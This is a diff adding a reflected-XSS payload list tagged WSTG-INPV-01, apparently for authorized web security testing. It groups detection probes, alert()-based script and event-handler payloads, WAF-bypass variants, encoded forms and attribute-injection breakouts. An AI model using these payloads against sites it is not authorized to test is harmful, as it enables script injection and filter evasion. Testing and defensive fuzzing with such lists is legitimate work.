@@ -1,0 +1,40 @@
+# XSS Reflected Payloads - WSTG-INPV-01
+# Detection payloads (légers, non-exécutables)
+<woma>
+<u>woma</u>
+"woma"
+'woma'
+woma<
+woma>
+<x
+# Confirmation payloads (exécution JS)
+<script>alert(1)</script>
+<script>alert('XSS')</script>
+<img src=x onerror=alert(1)>
+<img src=x onerror=alert('XSS')>
+<svg onload=alert(1)>
+<svg/onload=alert(1)>
+<body onload=alert(1)>
+<iframe src=javascript:alert(1)>
+"><script>alert(1)</script>
+'><script>alert(1)</script>
+"><img src=x onerror=alert(1)>
+# Bypass WAF
+<scr<script>ipt>alert(1)</scr</script>ipt>
+<ScRiPt>alert(1)</ScRiPt>
+<script>alert(String.fromCharCode(88,83,83))</script>
+<img src="x" onerror="alert(1)">
+<a href="javascript:alert(1)">click</a>
+javascript:alert(1)
+data:text/html,<script>alert(1)</script>
+<details/open/ontoggle=alert(1)>
+<input autofocus onfocus=alert(1)>
+# DOM contexts
+<script>alert(1)</script>
+%3Cscript%3Ealert(1)%3C/script%3E
+&lt;script&gt;alert(1)&lt;/script&gt;
+# Attribute injection
+" onmouseover="alert(1)
+" onclick="alert(1)
+" onfocus="alert(1)" autofocus="
+' onmouseover='alert(1)
